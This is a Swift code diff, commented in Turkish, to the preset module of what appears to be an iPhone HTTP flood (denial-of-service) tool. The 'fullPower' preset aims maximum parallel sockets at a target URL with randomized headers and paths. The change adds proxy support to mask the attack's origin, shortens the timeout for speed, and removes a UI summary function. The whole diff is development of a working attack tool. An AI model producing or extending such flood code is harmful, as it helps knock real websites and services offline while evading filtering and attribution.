@@ -3,7 +3,8 @@ import Foundation
 enum AutoPreset {
     /// iPhone 11 için gerçek tam güç konfigürasyonu.
     static func fullPower(for url: URL,
-                          duration: TimeInterval = 60) -> NWFloodConfig? {
+                          duration: TimeInterval = 60,
+                          proxy: ProxyConfig? = nil) -> NWFloodConfig? {
         guard let host = url.host, !host.isEmpty else { return nil }
         let useTLS = (url.scheme?.lowercased() == "https")
         let defaultPort: Int = useTLS ? 443 : 80
@@ -25,16 +26,10 @@ enum AutoPreset {
             body: nil,
             concurrency: DeviceCapability.maxNWSockets,
             duration: duration,
-            timeout: 8,
+            timeout: 3, // 8 yerine 3s (Hız için)
             randomizeHeaders: true,
-            randomizePath: true
+            randomizePath: true,
+            proxy: proxy
         )
-    }
-
-    /// Preset özeti — UI'da göstermek için.
-    static func describe(for url: URL) -> String {
-        guard let cfg = fullPower(for: url) else { return "Hedef geçersiz" }
-        let scheme = cfg.useTLS ? "HTTPS" : "HTTP"
-        return "\(scheme) · \(cfg.host):\(cfg.port) · \(cfg.concurrency) paralel · \(Int(cfg.duration))sn"
     }
 }
